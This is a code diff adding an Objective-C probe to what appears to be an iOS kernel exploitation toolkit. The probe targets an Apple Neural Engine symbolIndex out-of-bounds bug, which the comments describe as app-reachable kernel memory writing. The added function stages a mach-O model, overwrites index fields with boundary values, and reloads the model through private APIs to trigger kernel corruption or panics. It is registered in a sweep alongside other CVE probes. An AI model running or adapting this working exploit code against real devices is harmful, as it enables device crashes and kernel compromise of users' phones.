@@ -3530,6 +3530,101 @@ static void igmp_uaf_probe(void)
     log_line("[i] igmp: done\n");
 }
 
+// ===== CVE-2026-84494/112696: ANE program symbolIndex OOB =====
+// AppleH16ANEInterface kernel parser trusts program symbolIndex -> OOB
+// into kernel tables with storeback ("write kernel memory"). Reach:
+// _ANEClient loadModel -> programLoadFromMachoFile, app-reachable, no
+// entitlement (duper-cves 11_kext_oob PROVEN). We ship a known-good ANE
+// mach-O (weightBufs model_tmp.hwx) and fuzz index-bearing fields.
+static void ane_hwx_probe(void)
+{
+    log_line("[i] anehwx: ANE mach-O symbolIndex OOB start\n");
+    static void *ane_fw;
+    if (!ane_fw)
+        ane_fw = dlopen("/System/Library/PrivateFrameworks/"
+                        "AppleNeuralEngine.framework/AppleNeuralEngine",
+                        RTLD_NOW);
+    if (!ane_fw) { sum_line("anehwx: fw dlopen fail"); return; }
+    Class ANEClient = NSClassFromString(@"_ANEClient");
+    Class ANEModel  = NSClassFromString(@"_ANEModel");
+    if (!ANEClient || !ANEModel) { sum_line("anehwx: classes missing"); return; }
+
+    // stage mach-O into tmp
+    NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:
+                     @"ane_hwx.macho"];
+    NSString *res = [[NSBundle mainBundle] pathForResource:@"ane_hwx"
+                                                     ofType:@"bin"];
+    if (!res) { sum_line("anehwx: resource missing"); return; }
+    NSData *orig = [NSData dataWithContentsOfFile:res];
+    if (!orig || orig.length < 0x1000) { sum_line("anehwx: bad blob"); return; }
+    [orig writeToFile:tmp atomically:YES];
+    log_line("[i] anehwx: staged %lu bytes -> %@\n",
+             (unsigned long)orig.length, tmp);
+
+    id anec = [ANEClient performSelector:@selector(sharedConnection)];
+    if (!anec) { sum_line("anehwx: no sharedConnection"); return; }
+
+    // baseline load
+    NSURL *url = [NSURL fileURLWithPath:tmp];
+    id md = [ANEModel performSelector:@selector(modelAtURL:key:)
+                           withObject:url withObject:@""];
+    if (!md) { sum_line("anehwx: modelAtURL nil"); return; }
+    NSMutableDictionary *opts = [NSMutableDictionary dictionary];
+    [opts setValue:tmp forKey:@"kANEFIsInMemoryModelTypeKey"];
+    NSError *err = nil;
+    BOOL ok = ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))
+               objc_msgSend)(anec,
+                   @selector(loadModel:options:qos:error:),
+                   md, opts, 2, &err);
+    unsigned long long ph = [[md valueForKey:@"programHandle"]
+                             unsignedLongLongValue];
+    sum_line("anehwx: baseline load ok=%d handle=%#llx err=%@",
+             ok, ph, err.localizedDescription);
+    if (!ph) { log_line("[i] anehwx: baseline failed, skip fuzz\n"); return; }
+
+    // mutation sweep: try index-shaped u16/u32 fields across the file.
+    // symbolIndex candidates = nonzero u16/u32 in section payload areas.
+    NSMutableData *work = [orig mutableCopy];
+    uint8_t *b = work.mutableBytes;
+    NSUInteger len = work.length;
+    int tried = 0, loaded = 0;
+    // stride scan: mutate every u32 that looks like a small index field
+    for (NSUInteger off = 0x1000; off + 4 <= len && tried < 400;
+         off += 4) {
+        uint32_t v;
+        memcpy(&v, b + off, 4);
+        if (v == 0 || v > 0x10000) continue;   // plausible index/count
+        uint32_t orig_v = v;
+        // candidates: huge index, negative-as-u32, boundary values
+        static const uint32_t muts[] = { 0x7FFFFFFF, 0x80000000,
+                                         0xFFFFFFFE, 0x10000, 0xFFFF };
+        for (int m = 0; m < 5 && tried < 400; m++) {
+            memcpy(b + off, &muts[m], 4);
+            [work writeToFile:tmp atomically:YES];
+            @autoreleasepool {
+                NSURL *u2 = [NSURL fileURLWithPath:tmp];
+                id md2 = [ANEModel performSelector:@selector(modelAtURL:key:)
+                                       withObject:u2 withObject:@""];
+                if (!md2) continue;
+                NSMutableDictionary *o2 = [NSMutableDictionary dictionary];
+                [o2 setValue:tmp forKey:@"kANEFIsInMemoryModelTypeKey"];
+                NSError *e2 = nil;
+                ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))
+                 objc_msgSend)(anec,
+                     @selector(loadModel:options:qos:error:),
+                     md2, o2, 1, &e2);
+                unsigned long long h2 =
+                    [[md2 valueForKey:@"programHandle"] unsignedLongLongValue];
+                if (h2) loaded++;
+                tried++;
+            }
+        }
+        memcpy(b + off, &orig_v, 4);
+    }
+    sum_line("anehwx: fuzz done tried=%d loaded=%d - PANIC=hit", tried, loaded);
+    log_line("[i] anehwx: done\n");
+}
+
 // ===== CVE-2026-28819: Skywalk/AppleBCM packet_copy OOB write =====
 // Recon + selector sweep on IOSkywalkInterface / AppleBCMWLAN user clients.
 // The real trigger needs a crafted mbuf/pkt; first find what selectors
@@ -5713,6 +5808,7 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
         SWEEP_PHASE(ane_prewire_probe); // 43748 H11ANEIn prewire OOB heap write - may panic
         SWEEP_PHASE(ane_coreml_probe);  // 43748 CoreML 254-input addchain (iOS18-safe path) - may panic
+        SWEEP_PHASE(ane_hwx_probe);     // 84494/112696 ANE mach-O symbolIndex OOB - may panic
         SWEEP_PHASE(skywalk_probe);     // 28819 IOSkywalk/BCM user-client recon+selmap - may panic
         SWEEP_PHASE(iohid_leak_probe);  // 28943 IOHID getProperty KVA leak (no panic)
         SWEEP_PHASE(hidfp_uaf_probe);   // 28992 FastPath sel2/sel1 lifecycle race - may panic
